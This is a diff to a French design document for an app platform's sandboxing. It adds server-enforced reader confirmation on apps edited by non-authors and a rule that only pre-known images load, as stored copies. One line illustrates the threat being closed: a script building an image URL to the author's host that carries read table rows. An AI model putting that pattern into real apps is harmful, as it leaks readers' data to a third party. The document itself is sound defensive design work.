@@ -8,7 +8,8 @@ qui lance un agent. Capacité `me.app` : outil MCP `oto_apps`, REST `POST /api/m
 ## Ce qu'est une app
 
 - **Un manifeste** (JSONB) : les tableaux et champs qu'elle lit, les valeurs qu'elle
-  peut poser sur un champ (`set`), les colonnes qu'un formulaire peut remplir (`add`),
+  peut poser sur un champ (`set` : la liste de ses valeurs, ou `"text"` pour un texte
+  libre — email, téléphone, poste…), les colonnes qu'un formulaire peut remplir (`add`),
   les agents qu'elle lit — ou lance, avec `run: true` (et `input: true` pour leur
   passer un texte) —, `files: true` pour déposer des fichiers dans l'app.
 - **Du HTML**, exécuté par le front dans un cadre isolé (origine opaque, sans réseau,
@@ -399,8 +400,12 @@ qui contient le champ du périmètre, ou aucune.
 - Tant que la version servie a été écrite par une autre personne que son auteur, chaque
   geste de l'app (écrire dans un tableau, lancer un agent, déposer un fichier) demande
   l'accord du lecteur, avec ce qui part affiché : le clic dans l'app ne suffit plus
-  (§ Contrat de l'écran hôte, `confirm`). Une écriture de l'auteur lui-même (HTML,
-  manifeste, publication) reprend la version à son nom.
+  (§ Contrat de l'écran hôte, `confirm`). Le serveur l'EXIGE : sans `confirmed: true`,
+  posé par l'hôte après sa confirmation, le geste est refusé (403
+  `confirmation_required`). Une écriture de l'auteur lui-même (HTML, manifeste,
+  publication) reprend la version à son nom. Une personne qui atteint tout et ne change
+  que la carte (titre, vignette) en devient l'auteur, mais `edited_by` garde qui a écrit
+  le code servi : l'accord reste exigé.
 - L'auteur est prévenu par email quand une autre personne modifie son app.
 - Chaque version gardée nomme son auteur (`author`) et qui l'a écrite (`edited_by`).
 - Une app qui prête l'accès d'une personne (`op=act_as`) cesse de le prêter dès qu'une
@@ -691,6 +696,12 @@ qu'une app demande :
    l'iframe, et attendre un clic de confirmation dans ce chrome. **Annuler** : n'utiliser
    aucun jeton (il expire en deux minutes), rendre un refus à l'app.
 5. **Exécuter** l'appel (ou le dépôt) avec `consent`. Le jeton ne quitte pas l'hôte.
+   Après une confirmation dans son chrome (4), l'hôte ajoute `confirmed: true` (champ
+   `confirmed=true` du multipart pour un dépôt) — jamais recopié du message de l'app.
+   Le serveur l'exige quand la version servie a été écrite par un autre que son auteur,
+   jugé au moment de l'appel (une app réécrite entre le jeton et son usage compte) :
+   sans lui, 403 `confirmation_required`, AVANT de brûler le jeton — l'hôte peut alors
+   afficher le résumé et renvoyer le même jeton après l'accord.
 6. L'hôte n'affiche rien après un geste : l'app dessine son propre retour (`oto:done`,
    `oto.undo`, `oto:undone`).
 
@@ -707,14 +718,21 @@ l'extérieur » plus bas.
 jeton (origine `null`, pas de réseau) ; un agent ou un script porteur de clé non plus ;
 un jeton ne sert qu'une fois, deux minutes, au geste résumé — mêmes app, lecteur,
 action, arguments ; le résumé décrit les arguments que le serveur a jugés et que l'appel
-exécutera ; chaque geste est journalisé (`app_consents`).
+exécutera ; chaque geste est journalisé (`app_consents`) ; sur une version écrite par un
+autre que son auteur, aucun geste ne passe sans `confirmed: true`.
 
 **Ce qu'il ne peut pas garantir** : que le lecteur a voulu ce geste. Un clic dans une app
 déclenche ce que son manifeste permet, en son nom, sans résumé affiché, y compris une
 entrée remise à un agent. Le manifeste, auteur ∩ lecteur et le journal restent les bornes.
+`confirmed` n'est pas une preuve : le serveur ne voit pas l'écran ; il sait seulement que
+l'app, sans réseau ni jeton, ne l'envoie pas elle-même, et qu'un hôte qui le pose
+s'engage à avoir montré le résumé.
 
 - `write_cell` : un champ déclaré (`set`), à une valeur déclarée, avec la `_revision`
   montrée (sinon 400 `revision_required`) ; l'auteur doit pouvoir ÉCRIRE le tableau.
+  Un champ déclaré `"text"` prend toute chaîne d'au plus `MAX_TEXTE_LIBRE` (2 000)
+  caractères (sinon 400 `value_too_long`), le vide efface ; le format déclaré du champ
+  (email, url…) reste jugé par l'écriture. Même jeton, même résumé (la valeur entière).
 - `add_row` : colonnes déclarées (`add`) seules.
 - `start_agent` : un agent déclaré `run: true`, dans l'org du PROJET de l'app, au nom
   du lecteur par `run_now` (accès en écriture du lecteur, abonnement, modèle, clé) ;
@@ -795,8 +813,19 @@ WebRTC (constructeurs retirés — `webrtc 'block'` est ignoré, une requête ST
 le prefetch DNS, et `<link rel=preconnect>` (WebKit ouvrait une connexion). Restent,
 par construction : les chemins de requête vers les CDN permis et Google Fonts (une
 requête peut y porter des données, mais vers le CDN seul), et ce qu'un LECTEUR tape
-dans un faux formulaire d'une app — seule donnée que l'auteur n'a pas déjà. Et une
-adresse que le lecteur a vue en entier et choisi d'ouvrir (ci-dessous).
+dans un faux formulaire d'une app. Et une adresse que le lecteur a vue en entier et
+choisi d'ouvrir (ci-dessous).
+
+Pour une app écrite par son auteur, ces restes ne portent que ce que l'auteur atteint
+déjà. **Ce n'est plus vrai pour une version écrite par un éditeur sans les tableaux**
+(§ Modifier une app sans ses tableaux) : son code lit avec les droits auteur ∩ lecteur,
+qu'il n'a pas. Les gestes (écrire, ajouter, lancer, déposer) lui sont fermés sans
+l'accord explicite du lecteur, exigé par le serveur (`confirmed`). Les chemins de
+requête vers les CDN et Google Fonts restent ouverts : une donnée lue peut y partir,
+vers ces seuls services, sans que l'éditeur ait de moyen ordinaire de l'y relire. Ce
+n'est pas une garantie : qui ne veut pas courir ce risque ne donne Edit qu'à des
+personnes qui ont déjà les tableaux de l'app, et l'auteur est prévenu à chaque série
+d'écritures d'un autre.
 
 #### Liens vers l'extérieur (`oto.open`, 9/11/2026)
 
@@ -830,6 +859,72 @@ par l'hôte, après l'accord du lecteur :
   qui part ; une app garde ses adresses lisibles — pas de données tassées dans la
   requête (`?q=`) : un lecteur qui ne comprend pas une adresse ne l'ouvre pas.
 - **Pages de l'app** : inchangé — `<a href="#/route">` ou `oto.go("/route")`.
+
+#### Images : celles que la plateforme connaissait AVANT la lecture (`images_connues`)
+
+Une image est une requête : un cadre qui charge n'importe quelle image (`img-src
+https:`) laisse le script composer `<img src="https://hôte-de-l-auteur/?d=<lignes>">`
+pendant la lecture. **La règle : une app montre toute image dont l'adresse était connue
+avant d'être lue, et rien de ce qui est composé pendant.** Le cadre ne charge que notre
+stockage média ; l'image y est une COPIE.
+
+- **Tout le lot dort tant que l'instance ne pose pas `OTO_IMAGES_CONNUES_ENABLED=1`** :
+  ni apprentissage (aucune écriture ne remplit le registre), ni copie. Déployer ne change
+  rien.
+- **Connue** = écrite côté serveur, à un moment qui ne dépend d'aucun lecteur
+  (`oto_mcp/images_connues.py`) :
+  - dans le HTML ou le manifeste ENREGISTRÉ d'une app (création, mise à jour, patch,
+    restauration, publication, brouillon — `db/apps.apprendre_les_images`, au plus
+    `MAX_PAR_APP` par écriture) : là où le navigateur charge une image (`src`,
+    `srcset`, `poster`, `href` d'une `<image>` SVG, `url(…)` du CSS), telle quelle ;
+    ailleurs (chaîne de script, manifeste) seulement si elle a l'air d'une image —
+    jamais un `<a href>`, jamais un script ni une police ;
+  - dans une ligne d'un tableau QU'UNE APP LIT (le manifeste, vivant ou brouillon,
+    d'une app non archivée le déclare), une valeur qui a l'air d'une image (nom de
+    colonne, extension, hôte d'un service d'images ; une cellule en couches par sa seule
+    valeur ; au plus `MAX_PAR_LIGNE`) écrite par une source qui APPREND : `agent`,
+    `api`, `upload`, `import`, et `system` seulement s'il rejoue un outil nommé
+    (`ecriture_apprend`) — jamais la file de travail, les formules, la maintenance.
+- **Rattachée aux orgs qui l'ont apprise** (`images_connues_orgs`) : l'org de l'app,
+  l'org du tableau ; sans org, rien n'est appris. L'effacement d'une org retire ses
+  rattachements ; une adresse qui n'en a plus est retirée, sa copie avec (toutes
+  versions), par la boucle (`db/images_connues.balayer`).
+- **Plafonnée** : `MAX_PAR_ORG` adresses rattachées par org (2 000), `MAX_TOTAL` au
+  registre (50 000). Au-delà, une écriture n'apprend plus rien de neuf (journalisé) : un
+  import massif d'une org ne remplit ni le stockage ni la file des autres.
+- **Jamais par la session d'un lecteur** : `console` n'apprend pas. L'écran hôte d'une
+  page écrit par elle hors de `me.app.call` — une page dans un document écrit par les
+  routes de tableau, l'annulation d'un geste d'app aussi ; une page n'agit que par la
+  session de son lecteur. Le prix : une adresse tapée à la main dans un tableau n'est
+  pas apprise. En plus, tout `me.app.call` tient `images_connues.geste_d_app`. Et une
+  valeur DÉJÀ dans la ligne n'est pas apprise par l'écriture suivante
+  (`urls_des_lignes` compare à la ligne d'avant) : une formule, ou un agent qui réécrit
+  la ligne autour d'une autre colonne, ne la rend pas connue.
+- **Le registre** (`images_connues`, empreinte SHA-256 de la chaîne EXACTE, sans
+  normalisation) est posé dans la transaction de l'écriture, sous un point de
+  sauvegarde : son échec est journalisé, l'écriture reste faite.
+- **La copie** : la boucle `images_connues` (`images_connues_worker.py`, `tiers=True`,
+  éteinte tant que l'instance ne pose pas `OTO_IMAGES_CONNUES_ENABLED=1`) télécharge chaque adresse UNE fois par
+  `tools/web._fetch_http` — la garde d'egress à chaque redirection, 3 Mo au plus, format
+  lu sur les octets (png, jpeg, gif, webp ; jamais SVG) — et la dépose publique sous
+  `app-images/<empreinte>` (`media_store.upload_image_connue`). Panne passagère
+  (réseau, délai, 5xx, 429) ou imprévue : trois essais espacés ; le reste est `refusee`, définitif.
+- ⚠️ **Rien n'est téléchargé à cause d'une lecture** — ni copie à la demande, ni
+  rafraîchissement : l'auteur enregistrerait mille adresses et la page choisirait, à la
+  lecture, lesquelles demander. Une adresse signée qui expire (photo LinkedIn) est copiée
+  tant qu'elle vit, et la copie lui survit.
+- **Le front** réécrit chaque adresse d'image externe de la page (`src`, `srcset`,
+  `url()` du CSS, celles que le script pose) vers `<stockage>/app-images/<sha256>`, qu'il
+  calcule lui-même : pas de route, pas de liste à demander. Non copiée = 404, image
+  absente, rien ne sort.
+- **Ce qui n'est pas fermé ici** : un agent lancé par l'app avec `input: true` reçoit
+  ce que la page compose (le lecteur l'a vu et accepté) et peut le recopier dans une
+  ligne ou le lire sur le web — ce chemin sort déjà sans image. Les HTML d'app
+  enregistrés avant ce lot se reprennent (`oto-mcp maintenance images-connues-reprise`,
+  `docs/commands.md`) ; les LIGNES écrites avant lui ne sont pas reprises. La copie vit
+  sous une clé que l'adresse d'origine permet de calculer (`app-images/<sha256(url)>`,
+  c'est ce qui laisse le front réécrire sans route) : qui connaît l'adresse retrouve la
+  copie, tant qu'une org la rattache.
 
 ### Suivre les runs
 
